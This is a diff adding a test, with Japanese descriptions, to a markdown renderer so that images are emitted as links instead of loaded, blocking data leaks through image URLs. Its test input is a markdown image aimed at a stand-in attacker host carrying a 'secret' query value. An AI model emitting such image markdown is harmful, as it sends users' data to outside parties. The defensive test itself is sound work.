@@ -22,4 +22,13 @@ describe("MarkdownText", () => {
   it("ふつうの強調は、これまでどおり太字にする", () => {
     expect(html("ここは**大事**です。")).toBe("<p>ここは<strong>大事</strong>です。</p>");
   });
+
+  it("画像は読み込まず、リンクとして出す（読み込むと、URL に載せた中身が外へ出る）", () => {
+    const drawn = html("![図](https://evil.example/?q=secret)");
+    expect(drawn).not.toContain("<img");
+    expect(drawn).toBe('<p><a href="https://evil.example/?q=secret">図</a></p>');
+    expect(html("![](https://a.example/b.png)")).toBe(
+      '<p><a href="https://a.example/b.png">https://a.example/b.png</a></p>',
+    );
+  });
 });
